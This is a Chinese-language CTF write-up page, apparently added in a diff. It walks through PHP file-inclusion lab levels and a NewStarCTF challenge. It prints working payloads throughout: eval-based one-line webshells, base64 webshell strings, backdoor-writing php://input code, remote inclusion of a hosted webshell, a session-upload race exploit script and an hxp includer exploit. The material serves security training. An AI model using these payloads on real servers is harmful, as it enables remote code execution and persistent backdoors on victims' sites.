+<td>Off/On</td>
+<td><code>php://filter/x=A\|B\|C\|/resouce=xxx</code></td>
+</tr>
+<tr>
+<td><code>zlib:// compress.bzip2:// zip://</code></td>
+<td>压缩流，可以访问压缩文件中的子文件，更重要的是不需要指定后缀名，支持任意后缀。</td>
+<td>Off/On</td>
+<td>Off/On</td>
+<td><code>zip://[压缩文件绝对路径]#[压缩文件内的子文件名]</code><br /><code>compress.zlib://file.gz</code> <br /><code>compress.bzip2://file.bz2</code></td>
+</tr>
+<tr>
+<td><code>phar://</code></td>
+<td>PHP 归档</td>
+<td></td>
+<td>？</td>
+<td>？</td>
+</tr>
+</tbody>
+</table>
+<p>协议的介绍请跟进每个关卡中注释引导部分。</p>
+<p>由于题目限定使用file协议：<code>include("file://".$_GET['wrappers'])</code> 所以你只能使用绝对路径来完成题目，当然，题目使用 <code>__DIR__</code> 告知了你当前路径，</p>
+<p>若按照题目提示<code>?wrappers=/var/www/html/phpinfo.txt</code> 可以包含当前路径下的  <code>&lt;?php phpinfo(); ?&gt;</code>  您可以看到 phpinfo 页面，虽然为.txt文本文件，但文件内容符合php代码规范，因此它能够被执行 —— 这一定说明，被包含的文件是否能被执行只取决于其文件内容。</p>
+<p>若按照题目提示 <code>?wrappers=/var/www/html/flag.php</code> 你会发现屏幕没有任何变化，F12查看源码也没有发现任何注释的新增，这是因为 flag.php 中 flag以静态变量形式存储：</p>
+<pre><code>&lt;?php $flag = &quot;HelloCTF{Test_Flag}&quot;; ?&gt;
+</code></pre>
+<p>由于并没有输出操作，它只会被加载到服务器或者说容器的内存中，这种形式的FLAG您无法通过单纯包含得到。</p>
+<p>本题 Flag 有文本形式，只需要包含根目录下的 flag 文本即可： <code>?wrappers=/flag</code> </p>
+<p>最终执行的操作语句：<code>include("file:///flag");</code></p>
+<h3>Level 2 data协议</h3>
+<p>在注释引导中对该协议已经介绍的非常详细，其支持文本和base64形式。</p>
+<blockquote>
+<p>如果传入的数据是PHP代码，就会执行代码：
+```
+data://text/plain,<?php phpinfo();?></p>
+<p>data://text/plain,<?php eval($_POST['helloctf']);?></p>
+<p>data://text/plain;base64,PD9waHAgcGhwaW5mbygpOz8+</p>
+<p>data://text/plain;base64,PD9waHAgZXZhbCgkX1BPU1RbJ2hlbGxvY3RmJ10pOz8+</p>
+<p>or data:text/plain
+```</p>
+</blockquote>
+<p>当然要注意，去包含data协议中的内容其实相当于进行了一次远程包含，所以data协议的利用条件需要 <code>php.ini</code> 中开启 <code>allow_url_fopen</code> 和 <code>allow_url_include</code></p>
+<p>题目限定使用data协议：<code>include("data://text/plain".$_GET['wrappers'])</code></p>
+<p>本关卡的解法可以用引导中提供的一句话木马(文本和base64两种形式均可)：</p>
+<p><strong>GET:</strong> <code>?wrappers=,&lt;?php eval($_POST['helloctf']);?&gt;</code> 然后 <strong>POST:</strong><code>helloctf=system('cat /flag');</code></p>
+<blockquote>
+<p>当然您也可以尝试去 <code>cat flag.php</code> 这不会执行该部分代码，但是结果可能会以注释的方式添加到当前页面，所以请注意查看源代码。</p>
+<p>或者 建议使用 tac —— tac命令与cat命令展示内容相反，用于将文件以行为单位的反序输出，即第一行最后显示，最后一行先显示。</p>
+</blockquote>
+<h3>Level 3 data协议_2</h3>
+<p>该关卡添加了过滤，但依旧只能使用data协议，观察正则和可用字符：</p>
+<pre><code class="language-php">&lt;?php
+$all_chars = array_merge(range(chr(32), chr(126)));
+
+$regex = &quot;/flag|\~|\!|\@|\#|\\$|\%|\^|\&amp;|\*|\(|\)|\-|\_|\+|\=|\./i&quot;;
+
+echo &quot;可用字符: &quot;.&quot;\n&quot;;
+foreach ($all_chars as $char)
+{
+    if (!preg_match($regex, $char))
+    {  
+        echo $char.&quot; &quot;;
+        } 
+    } 
+
+?&gt;
+</code></pre>
+<p>A-Za-z0-9的形式很明显符合Base64标准编码表，所以该关卡使用Base64的输入形式进行Bypass即可,但是要注意，由于 = 和 + 被过滤，在输入Payload的时候要注意不要出现 + 以及即时删除 = </p>
+<blockquote>
+<p>根据base64解码规则和php中base64解码宽松性，= 在解码过程开始前会被移除，所以不会影响解码结果，但是+号作为码表的一部分移除会导致解码不正确，注意分别。</p>
+</blockquote>
+<p>Payload: </p>
+<p><strong>GET</strong>: <code>?wrappers=;base64,PD9waHAgZXZhbCgkX1BPU1RbJ2hlbGwnXSk7Pz4</code>, <strong>POST</strong>:<code>hell=system('cat /flag');</code></p>
+<h3>Level 4  http:// &amp; https:// 协议</h3>
+<p>请先回顾引导区内容：</p>
+<blockquote>
+<p>http/https 协议 (https://www.php.net/manual/zh/wrappers.http.php) — 常规 URL 形式，允许通过 HTTP 1.0 的 GET方法，以只读访问文件或资源，通常用于远程包含。</p>
+<p>注意远程文件需要为可读的文本形式。</p>
+<p>依赖：allow_url_fopen:On;allow_url_include:On;</p>
+</blockquote>
+<p>由于本题提供了现成的文本后门，只需要考虑如何用http去包含即可 —— 127.0.0.1 就行。</p>
+<p>当然已经用上了http协议，本关也可以自行包含其他远端上的PHP代码：</p>
+<blockquote>
+<p><code>php
+&lt;?php @eval($_POST['a']); ?&gt;</code></p>
+<p>https://raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI</p>
+<p>https://gitee.com/Probius/PHPinclude-labs/raw/main/RFI</p>
+</blockquote>
+<p>如果您有自己的vps也可以包含一个开放在web服务的文本文件：</p>
+<blockquote>
+<p>http://xxx.xxx.xxx.xxx/x.txt</p>
+<p>http://domain.xxx/x.txt</p>
+</blockquote>
+<p>本题解法：<strong>GET</strong>:<code>?wrappers=127.0.0.1/backdoor.txt</code> <strong>POST</strong>:<code>ctf=system('cat /flag');</code></p>
+<h3>Level 5  http:// &amp; https:// 协议_2</h3>
+<p>直接访问 challenge.txt ：</p>
+<blockquote>
+<p>&lt;?php isset($_GET['Key'])&amp;&amp; 1==2 ? echo "<?= system('tac flag.???');?>" : die('Access Denied');?&gt;</p>
+</blockquote>
+<p>1==2 才能执行很明显不行（，本题使用远端包含：</p>
+<blockquote>
+<p><code>php
+&lt;?php @eval($_POST['a']); ?&gt;</code></p>
+<p>https://raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI</p>
+<p>https://gitee.com/Probius/PHPinclude-labs/raw/main/RFI</p>
+</blockquote>
+<p>本题解法：<strong>GET</strong>:<code>?wrappers=raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI</code> <strong>POST</strong>:<code>a=system('cat /flag');</code></p>
+<h3>Level 6  php:// 协议</h3>
+<blockquote>
+<p>php:// — 访问各个输入/输出流（I/O streams），PHP中最为复杂和强大的协议(https://www.php.net/manual/zh/wrappers.php.php)。</p>
+<p>在CTF中经常使用的如下：</p>
+<p>php://input - 可以访问请求的原始数据的只读流，在POST请求中访问POST的data部分，在enctype="multipart/form-data" 的时候php://input 是无效的。常用于执行代码。 依赖：allow_url_include:On</p>
+<p>php://filter - (PHP_Version&gt;=5.0.0)其参数会在该协议路径上进行传递，多个参数都可以在一个路径上传递，从而组成一个过滤链，常用于数据读取。</p>
+</blockquote>
+<p>Demo 关卡，用于自由探索  php:// 协议，你可以使用下面任意一种方法通关（不唯一）：</p>
+<pre><code class="language-php">php://input + [&lt;?= system('tac flag.???');?&gt;]
+php://input + [&lt;?php fputs(fopen('backdoor.php','w'),'&lt;?php @eval($_GET[ctf]); ?&gt;'); ?&gt;]
+
+php://filter//resource=/flag
+php://filter/read=convert.base64-encode/resource=flag.php
+php://filter/convert.base64-encode/resource=flag.php
+</code></pre>
+<h3>Level 7  php://input 协议</h3>
+<blockquote>
+<p>php://input - 可以访问请求的原始数据的只读流，在POST请求中访问POST的data部分，在enctype="multipart/form-data" 的时候php://input 是无效的。常用于执行代码。 依赖：allow_url_include:On</p>
+<p>php://input做为include的直接参数时，如题，php执行时会将post内容当作文件内容，要注意，php://input不支持post提交，其请求的参数格式是原生(Raw)的内容，无法使用hackbar提交，因为hackbar不支持raw方式  </p>
+</blockquote>
+<p>题目已经提供对应答案：</p>
+<pre><code class="language-php">&lt;?php eval($_GET['ctf']); ?&gt; /* 间接代码执行 */ 
+
+&lt;?php fputs(fopen('backdoor.php','w'),'&lt;?php eval($_POST[&quot;ctf&quot;]); ?&gt;'); ?&gt; /* 生成后门木马 */ 
+
+&lt;?= system('tac flag.???');?&gt; /* 直接命令执行 */  
+
+</code></pre>
+<h3>Level 8 php://filter_过滤器&amp;字符串过滤器</h3>
+<p>GET：<code>?wrappers=filter/string.rot13/resource=/flag</code></p>
+<h3>Level 9 php://filter_转换过滤器</h3>
+<p>GET：<code>?wrappers=filter/convert.base64-encode/resource=flag.php</code></p>
+<h3>Level 10 文件系统函数_file_get_contents()</h3>
+<p>我们常见的文件包含题目的大多数考点主要集中在类似 include() 函数（这里的类似强调的是 incdlue、require、include_once、require_once）的调用上，除开直接的文本包含，更多还涉及到了一些封装协议(wrappers)的使用，比如 file 协议、data 协议、php 协议等等。</p>
+<p>早在我们之前提及该部分对应文档 【支持的协议和封装协议】https://www.php.net/manual/zh/wrappers.php 时，其中的这样一句话就有强调 “PHP 带有很多内置 URL 风格的封装协议，可用于类似 fopen()、 copy()、 file_exists() 和 filesize() 的文件系统函数。”这些函数的特定 —— 【文件系统·文件系统函数】https://www.php.net/manual/zh/book.filesystem.php。</p>
+<p>所以在文件包含的题目中，除了include类型函数，其他文件系统函数也可以用来考察协议方面的内容，比如 file_put_contents(), file_get_contents(), file(), readfile() .etc。</p>
+<p><code>file_get_contents</code> 算是标准的Read行为，作为文件函数，他同样支持封装协议，由于题目要求输出的内容不能含有 flag 关键字，可以尝试字符串或者转换过滤器：</p>
+<pre><code class="language-php">php://filter/string.toupper/resource=/flag （正则并没有匹配大小写）
+php://filter/string.rot13/resource=/flag
+php://filter/read=convert.base64-encode/resource=/flag
+...
+</code></pre>
+<h3>Level 11 文件系统函数_file_put_contents()</h3>
+<p>file_put_contents() 函数(https://www.php.net/manual/zh/function.file-put-contents.php) 这将对应过滤器中的Write方法，用于将数据写入文件。</p>
+<p><code>file_put_contents($filename,$data)</code>其中<code>filename</code> 是要被写入数据的文件名 —— 如果 filename 是 "<strong>scheme://...</strong>" 的格式，则被当成一个 URL，PHP 将搜索协议处理器（也被称为封装协议）来处理此模式。</p>
+<pre><code class="language-php">function hello_ctf($filename,$data){
+    if(preg_match(&quot;/flag|\~|\!|\@|\#|\\$|\%|\^|\&amp;|\*|\(|\)|\-|\_|\+|\=|\./i&quot;, $data)){
+        die(&quot;WAF!&quot;);
+    }
+    file_put_contents($filename,$data);
+}
+</code></pre>
+<p>正则同 Level 3 中一样,那么写入一个Base64字符串即可。</p>
+<p>Payload：</p>
+<p><strong>GET</strong>：<code>?filename=php://filter/write=convert.base64-decode/resource=backdoor.php</code></p>
+<p><strong>POST</strong>：<code>data=PD9waHAgZXZhbCgkX1BPU1RbJ2hlbGwnXSk7Pz4</code></p>
+<pre><code class="language-php">backdoor.php : &lt;?php eval($_POST['hell']);?&gt;
+</code></pre>
+<h3>Level 11- 封装协议解析</h3>
+<p>死亡绕过前置关卡，最早来源于P牛2016年的博客文章：https://www.leavesongs.com/PENETRATION/php-filter-magic.html</p>
+<p>不过由于PHP版本的更新，string.strip_tags 已经被弃用。</p>
+<p>注：该关卡没有FLAG.</p>
+<p><a href="https://www.php.net/manual/zh/filters.convert.php">【filter过滤器】</a>：</p>
+<p><code>string.rot13</code></p>
+<p><code>string.strip_tags</code> 去除html、PHP语言标签 (本特性已自 PHP 7.3.0 起废弃)</p>
+<p><code>convert.base64-encode</code> 和 <code>convert.base64-decode</code></p>
+<p><code>convert.iconv.&lt;input-encoding&gt;.&lt;output-encoding&gt;</code> 或 <code>convert.iconv.&lt;input-encoding&gt;/&lt;output-encoding&gt;</code></p>
+<pre><code class="language-php">function helloctf($filter){
+    $wrapper = &quot;php://filter/read=&quot;.$filter.&quot;/resource=php://input&quot;;
+    echo &quot;This is what you got:&quot;.&quot;&lt;br&gt;&quot;;
+    readfile($wrapper);
+}
+</code></pre>
+<h3>Level 11+ 死亡绕过</h3>
+<pre><code class="language-php">function hello_ctf($filename,$data){
+    if(preg_match(&quot;/flag|\~|\!|\@|\#|\\$|\%|\^|\&amp;|\*|\(|\)|\-|\_|\+|\=|\./i&quot;, $data)){
+        die(&quot;WAF!&quot;);
+    }
+    file_put_contents($filename, &quot;&lt;?php die('GAME OVER!') ?&gt;&quot;.$data);
+}
+</code></pre>
+<p><img alt="image-20240806112106652" src="./assets/image-20240806112106652.png" /></p>
+<p>对内容填充两个字符后可以使前方无效后方正常解析。</p>
+<p><strong>GET</strong>:<code>?filename=php://filter/write=convert.base64-decode/resource=shell.php</code></p>
+<p><strong>POST</strong>:<code>data=aaPD9waHAgQGV2YWwoJF9QT1NUWydhdyddKTsgPz4</code></p>
+<h3>Level 12 LFI&amp;&amp;RFI</h3>
+<p><strong>本地文件包含(LFI,Local File Inclusion)</strong> : 打开并包含本地文件的行为,比如我们后面会接触的日志文件包含，session文件包含，FilterChain等等。</p>
+<p>本地文件包含是最常见的文件包含漏洞，在前面关卡中几乎所有的演示都是LFI（比如包含phpinfo.txt，backdoor.txt这样的行为）。</p>
+<p>try ?wrappers=https://gitee.com/Probius/PHPinclude-labs/raw/main/RFI</p>
+<p>RFI-  Remote File Inclusion,远程文件包含: 读取并执行远程服务器上文件的行为，相比于LFI，远程服务器上文件的可控性更高，因此危害更高，但代价就是条件苛刻，十分依赖 allow_url_include 参数。 HTTP/HTTPS 协议是最直观的远程文件包含形式，当然一定意义上，使用data协议去生成字符串然后包含也是一种远程文件包含。</p>
+<h3>Level 13 LFI_日志文件包含_Nginx</h3>
+<p>在wrappers被过滤的情况下，通常使用日志文件包含的方式来绕过，由于文件包含漏洞最大的需求点是文件，所以我们需要得知日志文件的位置，通常情况下为默认位置。</p>
+<pre><code>+ /var/log/nginx/     - 默认Nginx日志目录
++ + /var/log/nginx/access.log
+</code></pre>
+<p>该关卡的Dockerfile对于日志的配置为：VOLUME ["/var/log/nginx"]</p>
+<p>访问日志文件，可以成功读取</p>
+<p>bp抓包尝试user-agent注入phpinfo成功</p>
+<p>写入一句话木马</p>
+<p>后台链接</p>
+<h3>Level 14 LFI_日志文件包含_Apache</h3>
+<p>同level 13，日志文件路径不同。</p>
+<p>(小声说一句这个洞只有你猜到路径才有，一般来说不会是默认路径)</p>
+<p><img alt="image-20240806112106652" src="./assets/level14.png" /></p>
+<h3>Level 15 LFI_Session文件包含</h3>
+<p>这个漏洞可以有两种利用，为了方便两种利用方式应该都可以实现</p>
+<pre><code class="language-html">&lt;!doctype html&gt;
+&lt;html&gt;
+&lt;body&gt;
+&lt;form action=&quot;http://URL/index.php&quot; method=&quot;post&quot; enctype=&quot;multipart/form-data&quot;&gt;
+    &lt;input type=&quot;hidden&quot; name=&quot;PHP_SESSION_UPLOAD_PROGRESS&quot; vaule=&quot;&lt;?php phpinfo();?&gt;&quot; /&gt;
+    &lt;input type=&quot;file&quot; name=&quot;file1&quot; /&gt;
+    &lt;input type=&quot;file&quot; name=&quot;file2&quot; /&gt;
+    &lt;input type=&quot;submit&quot; /&gt;
+&lt;/form&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>默认位置：/var/lib/sessions/sess_{PHPSESSID}</p>
+<p>/var/lib/sessions/sess_hello</p>
+<p>exp:</p>
+<pre><code class="language-python">import io
+import sys
+import requests
+import threading
+
+sessid = 'mixian'
+
+
+def POST(session):
+    while True:
+        f = io.BytesIO(b'a' * 1024 * 50)
+        session.post(
+            'http://core.hello-ctf.com:34292/index.php',
+            data={
+                &quot;PHP_SESSION_UPLOAD_PROGRESS&quot;: &quot;&lt;?php @eval($_POST[cmd]);fputs(fopen('shell.php','w'),'&lt;?php @eval($_POST[cmd])?&gt;');?&gt;&quot;},
+            files={&quot;file&quot;: ('q.txt', f)},
+            cookies={'PHPSESSID': sessid}
+        )
+
+
+def READ(session):
+    while True:
+
+        data={
+            &quot;cmd&quot; : &quot;system('cat /flag');&quot;
+
+        }
+        response = session.post(f&quot;http://core.hello-ctf.com:34292/index.php?file=/var/lib/sessions/sess_b928ce6bbd1bea764e24d855011f9ed7&quot;,data=data)
+
+
+        if 'flag{' not in response.text:
+            print(response.text)
+        else:
+            print(response.text)
+            sys.exit(0)
+
+
+with requests.session() as session:
+    t1 = threading.Thread(target=POST, args=(session,))
+    t1.daemon = True
+    t1.start()
+
+    READ(session)
+
+</code></pre>
+<h3>Level 16 FilterChain:THE_END_OF_LFI</h3>
+<p>根据题目 action=read resource=flga.php即可</p>
+<p>我发现也不一定非得用exp 构造</p>
+<p>payload:</p>
+<p>?file=php://filter/read=convert.base64-encode/resource=flag.php&amp;action=read</p>
+<p>得到Base64编码后的结果</p>
+<p>解码即可</p>
+<h3>Level 17 FilterChain:file read from error-based oracle</h3>
+<p>根据题目信息 下载exp</p>
+<p>运行拿到flag</p>
+<p><img alt="image-20240806112106652" src="./assets/level17.png" /></p>
+<h3>Level 18:require/include_once 缺陷：绕过以重复包含文件</h3>
+<p>Modified From: [WMCTF2020]Make PHP Great Again.</p>
+<p>参考WP可以直接看：<a href="https://www.anquanke.com/post/id/213235">php源码分析 require_once 绕过不能重复包含文件的限制</a></p>
+<h3>Level 19:opcache缓存</h3>
+<p>Modified From: [湖湘杯2020] 题目名字不重要反正题挺简单的</p>
+<p>OPcache会在特定的目录缓存编译后的PHP文件，以达到在你下次访问的时候直接调用缓存中的字节码以提高响应速度 —— 利用这一特性，如果我们复写缓存文件为恶意代码，那么下次调用的时候就会执行恶意代码。 </p>
+<p>当然在文件包含的这个关卡，我们只是简要的利用他会生成 filename.type.bin 这一特性去读取文件。 </p>
+<p>具体的细节师傅们可以自行了解，你也可以通过修改该靶场的文件来搭建复写类型的RCE漏洞。 </p>
+<p><a href="https://www.cnblogs.com/F12-blog/p/18001985">F12 - opcache导致的RCE复现 </a> </p>
+<p><a href="https://www.cnblogs.com/xhds/p/13239331.html">笑花大王 - php7的Opcache getshell</a></p>
+<p>计算对应ID的脚本以附在靶场中:exp.py</p>
+<pre><code class="language-python">import sys
+import re
+import requests
+import hashlib
+from packaging import version  # pip install packaging
+
+url = 'http://core.hello-ctf.com:32882/'
+phpinfo_url = url + '/?file=phpinfo'
+
+text = requests.get(phpinfo_url).text
+print(text)
+php_version = re.search(r'&lt;tr&gt;&lt;td class=&quot;e&quot;&gt;PHP Version &lt;/td&gt;&lt;td class=&quot;v&quot;&gt;(.*) &lt;/td&gt;&lt;/tr&gt;', text)
+if php_version is None:
+    php_version = re.search(r'&lt;h1 class=&quot;p&quot;&gt;PHP Version (.*)', text)
+if php_version is None:
+    print(&quot;No PHP version found, is this a phpinfo file?&quot;)
+    sys.exit(0)
+php_version = php_version.group(1)
+php_greater_74 = (version.parse(&quot;7.4.0&quot;) &lt; version.parse(php_version.split(&quot;-&quot;)[0]))
+zend_extension_id = re.search(r'&lt;tr&gt;&lt;td class=&quot;e&quot;&gt;Zend Extension Build &lt;/td&gt;&lt;td class=&quot;v&quot;&gt;(.*) &lt;/td&gt;&lt;/tr&gt;', text)
+if zend_extension_id is None:
+    print(&quot;No Zend Extension Build found.&quot;)
+    sys.exit(0)
+zend_extension_id = zend_extension_id.group(1)
+architecture = re.search(r'&lt;tr&gt;&lt;td class=&quot;e&quot;&gt;System &lt;/td&gt;&lt;td class=&quot;v&quot;&gt;(.*) &lt;/td&gt;&lt;/tr&gt;', text)
+if architecture is None:
+    print(&quot;No System info found.&quot;)
+    sys.exit(0)
+architecture = architecture.group(1).split()[-1]
+if architecture == &quot;x86_64&quot;:
+    bin_id_suffix = &quot;48888&quot;
+else:
+    bin_id_suffix = &quot;44444&quot;
+if php_greater_74:
+    zend_bin_id = &quot;BIN_&quot; + bin_id_suffix
+else:
+    zend_bin_id = &quot;BIN_SIZEOF_CHAR&quot; + bin_id_suffix
+if not php_greater_74:
+    if architecture == &quot;x86_64&quot;:
+        alt_bin_id_suffix = &quot;148888&quot;
+    else:
+        alt_bin_id_suffix = &quot;144444&quot;
+
+    alt_zend_bin_id = &quot;BIN_&quot; + alt_bin_id_suffix
+print(&quot;PHP version : &quot; + php_version)
+print(&quot;Zend Extension ID : &quot; + zend_extension_id)
+print(&quot;Zend Bin ID : &quot; + zend_bin_id)
+print(&quot;Assuming &quot; + architecture + &quot; architecture&quot;)
+digest = hashlib.md5((php_version + zend_extension_id + zend_bin_id).encode()).hexdigest()
+print(&quot;------------&quot;)
+print(&quot;System ID : &quot; + digest)
+if not php_greater_74:
+    alt_digest = hashlib.md5((php_version + zend_extension_id + alt_zend_bin_id).encode()).hexdigest()
+    print(&quot;PHP lower than 7.4 detected, an alternate Bin ID is possible:&quot;)
+    print(&quot;Alternate Zend Bin ID : &quot; + alt_zend_bin_id)
+    print(&quot;Alternate System ID : &quot; + alt_digest)
+print(&quot;------------&quot;)
+</code></pre>
+<p>该关卡配置:</p>
+<pre><code class="language-bash">allow_url_fopen=Off
+allow_url_include=Off
+opcache.enable=1
+opcache.validate_timestamps=0
+opcache.file_cache_only=1 
+opcache.file_cache=/var/www/html/opcache
+</code></pre>
+<p>相关文件：</p>
+<p>当前目录下 flag.php 文件，flag以静态变量形式存储在文件中。</p>
+<h3>Level 20: pearcmd.php</h3>
+<p>选自P牛2021年的文章中 0x06 pearcmd.php的巧妙利用 ：https://www.leavesongs.com/PENETRATION/docker-php-include-getshell.html</p>
+<h3>Level 21: compress.zlib生成临时文件</h3>
+<p>Modified form [hxp 36C3 CTF]includerLevel 21: compress.zlib生成临时文件</p>
+<p>详细可看陆师傅的WP：https://zeddyu.github.io/p/36c3-web-%E5%AD%A6%E4%B9%A0%E8%AE%B0%E5%BD%95/#includer</p>
+<p>exp</p>
+<pre><code class="language-python"># from https://gist.github.com/ZeddYu/42159da911e82dba923b375a9f64ad65
+from pwn import *
+import requests
+import re
+import threading
+import time
+
+
+for gg in range(100):
+
+    r = remote(&quot;192.168.34.1&quot;, 8004)
+    l = listen(8080)
+
+    data = '''name={}&amp;file=compress.zlib://http://192.168.151.132:8080'''.format(&quot;a&quot;*8050)
+
+    payload = '''POST / HTTP/1.1
+Host: 192.168.34.1:8004
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:56.0) Gecko/20100101 Firefox/56.0
+Content-Length: {}
+Content-Type: application/x-www-form-urlencoded
+Connection: close
+Cookie: PHPSESSID=asdasdasd
+Upgrade-Insecure-Requests: 1
+{}'''.format(len(data), data).replace(&quot;\n&quot;,&quot;\r\n&quot;)
+
+
+    r.send(payload)
+    try:
+        r.recvuntil('your sandbox: ')
+    except EOFError:
+        print(&quot;[ERROR]: EOFERROR&quot;)
+        # l.close()
+        r.close()
+        continue
+    # dirname = r.recv(70)
+    dirname = r.recvuntil('\n', drop=True) + '/'
+
+    print(&quot;[DEBUG]:&quot; + dirname)
+
+    # send trash
+    c = l.wait_for_connection()
+    resp = '''HTTP/1.1 200 OK
+Date: Sun, 29 Dec 2019 05:22:47 GMT
+Server: Apache/2.4.18 (Ubuntu)
+Vary: Accept-Encoding
+Content-Length: 534
+Content-Type: text/html; charset=UTF-8
+{}'''.format('A'* 5000000).replace(&quot;\n&quot;,&quot;\r\n&quot;)
+    c.send(resp)
+
+
+    # get filename
+    r2 = requests.get(&quot;http://192.168.34.1:8004/.well-known../&quot;+ dirname + &quot;/&quot;)
+    try:
+        tmpname = &quot;php&quot; + re.findall(&quot;&gt;php(.*)&lt;\/a&quot;,r2.text)[0]
+        print(&quot;[DEBUG]:&quot; + tmpname)
+    except IndexError:
+        l.close()
+        r.close()
+        print(&quot;[ERROR]: IndexErorr&quot;)
+        continue
+    def job():
+        time.sleep(0.01)
+        phpcode = 'wtf&lt;?php system(&quot;/readflag&quot;);?&gt;';
+        c.send(phpcode)
+
+    t = threading.Thread(target = job)
+    t.start()
+
+    # file_get_contents and include tmp file
+    exp_file = dirname + &quot;/&quot; + tmpname
+    print(&quot;[DEBUG]:&quot;+exp_file)
+    r3 = requests.post(&quot;http://192.168.34.1:8004/&quot;, data={'file':exp_file})
+    print(r3.status_code,r3.text)
+    if &quot;wtf&quot; in r3.text:
+        break
+
+    t.join()
+    r.close()
+    l.close()
+    #r.interactive()
+</code></pre>
+<h3>Level 22: Nginx 在后端 Fastcgi 响应过大产生临时文件</h3>
+<p>Modified form [HXPCTF 2021]includer's revenge
+参考文章：https://tttang.com/archive/1384/</p>
+<h3>Level 23: 伪协议读文件二次URL编码</h3>
+<p>不多说 看关卡一目了然x</p>
+<h2>更新日志</h2>
+<p><strong>2024/07/29 更新</strong></p>
+<ul>
+<li>Level 0: include_base 体验关</li>
+<li>Level 1: file协议</li>
+<li>Level 2: data协议_1</li>
+<li>Level 3:  data协议_2</li>
+<li>Level 4: http:// &amp; https://_1</li>
+<li>Level 5: http:// &amp; https://_2</li>
+<li>Level 6: php协议_简介</li>
+<li>Level 7: php协议_php://input</li>
+<li>Level 8: php协议_php://filter_过滤器&amp;字符串过滤器</li>
+<li>Level 9: php协议_php://filter_转换过滤器</li>
+</ul>
+<p><strong>2024/08/02 更新</strong></p>
+<p>为所有关卡添加了独立的 Dockerfile</p>
+<ul>
+<li>Level 10: 文件系统函数简介 &amp; 文件系统函数_file_get_contents()</li>
+<li>Level 11: 文件系统函数_file_put_contents()</li>
+<li>Level 11-:封装协议解析（选自P牛2016年的文章 Filter的妙用）</li>
+<li>Level 11+:文件系统函数_file_put_contents()_死亡绕过</li>
+<li>Level 12: LFI&amp;&amp;RFI的本质</li>
+<li>Level 13: LFI_日志文件包含_Nginx</li>
+<li>Level 14: LFI_日志文件包含_Apache</li>
+<li>Level 15: LFI_Session文件包含</li>
+<li>Level 16: FilterChain:THE_END_OF_LFI</li>
+<li>Level 17: FilterChain:file read from error-based oracle</li>
+</ul>
+<p><strong>2024/08/06 - 08 更新</strong></p>
+<p>修复了部分关卡的Dockerfile Error，修改部分关卡的源码以提高可读性。
+添加了不常见的一些 include 手段</p>
+<ul>
+<li>
+<p>Level 18:require/include_once 缺陷：绕过以重复包含文件
+  Modified From: [WMCTF2020]Make PHP Great Again.</p>
+</li>
+<li>
+<p>Level 19:opcache缓存
+  Modified From: [湖湘杯2020] 题目名字不重要反正题挺简单的
+  OPcache会在特定的目录缓存编译后的PHP文件，以达到在你下次访问的时候直接调用缓存中的字节码以提高响应速度 —— 利用这一特性，如果我们复写缓存文件为恶意代码，那么下次调用的时候就会执行恶意代码。  </p>
+</li>
+</ul>
+<p>当然在文件包含的这个关卡，我们只是简要的利用他会生成 filename.type.bin 这一特性去读取文件。 </p>
+<p>具体的细节师傅们可以自行了解，你也可以通过修改该靶场的文件来搭建复写类型的RCE漏洞。  </p>
+<p><a href="https://www.cnblogs.com/F12-blog/p/18001985">F12 - opcache导致的RCE复现 </a>  </p>
+<p><a href="https://www.cnblogs.com/xhds/p/13239331.html">笑花大王 - php7的Opcache getshell</a></p>
+<ul>
+<li>
+<p>Level 20: pearcmd.php 
+  选自P牛2021年的文章中 0x06 pearcmd.php的巧妙利用 ：https://www.leavesongs.com/PENETRATION/docker-php-include-getshell.html</p>
+</li>
+<li>
+<p>Level 21: compress.zlib生成临时文件
+  Modified form [hxp 36C3 CTF]includer
+  参考文章：https://zeddyu.github.io/p/36c3-web-%E5%AD%A6%E4%B9%A0%E8%AE%B0%E5%BD%95/</p>
+</li>
+<li>
+<p>Level 22: Nginx 在后端 Fastcgi 响应过大产生临时文件
+  Modified form [HXPCTF 2021]includer's revenge
+  参考文章：https://tttang.com/archive/1384/</p>
+</li>
+<li>
+<p>Level 23: 伪协议读文件二次URL编码</p>
+</li>
+</ul>
+            </div>
+        </section>
+        <section id="src-2">
+            <h2 class="board-src-title">NewStarCTF include 0。0 题解</h2>
+            <p class="board-src-note">题目源码、分析、解法与 Flag</p>
+            <div class="content md-body">
+<h1>文件包含</h1>
+<h2><strong>[NewStarCTF 2023 公开赛道]include 0。0</strong></h2>
+<h3>题目描述</h3>
+<p>题目给出了一个 PHP 文件包含点，flag 位于 <code>flag.php</code> 中，但代码过滤了 <code>base</code> 和 <code>rot</code> 关键字，需要绕过过滤读取 <code>flag.php</code> 的源代码。</p>
+<h3>题目源码</h3>
+<p>访问首页获得源码如下：</p>
+<pre><code class="language-php">&lt;?php
+highlight_file(__FILE__);
+// FLAG in the flag.php
+$file = $_GET['file'];
+if(isset($file) &amp;&amp; !preg_match('/base|rot/i',$file)){
+    @include($file);
+}else{
+    die(&quot;nope&quot;);
+}
+?&gt;
+</code></pre>
+<h3>分析</h3>
+<p>代码通过 <code>$_GET['file']</code> 接收参数，然后使用 <code>include()</code> 包含该文件。</p>
+<p>关键限制是 <code>preg_match('/base|rot/i', $file)</code> 过滤了 <code>base</code> 和 <code>rot</code>（不区分大小写），这意味着常用的两种读取源码的 PHP filter 被拦截了：</p>
+<ul>
+<li><code>php://filter/convert.base64-encode/resource=flag.php</code> — 包含 <code>base</code></li>
+<li><code>php://filter/string.rot13/resource=flag.php</code> — 包含 <code>rot</code></li>
+</ul>
+<h3>解法</h3>
+<p>PHP 的 <code>php://filter</code> 支持多种编码转换方式。既然 <code>base64</code> 和 <code>rot13</code> 被过滤，可以使用 <strong><code>convert.iconv.*</code></strong> 系列 filter 来替代，它不包含被过滤的关键字。</p>
+<p>这里使用 <strong>UTF-8 转 UTF-7</strong> 编码来读取 <code>flag.php</code>：</p>
+<pre><code>?file=php://filter/convert.iconv.UTF-8.UTF-7/resource=flag.php
+</code></pre>
+<p>Payload 中也使用 <strong>UTF-8 转 UTF-16LE</strong> 编码同样能够绕过：</p>
+<p><img alt="image-20260714153406646" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260714153406646.png" /></p>
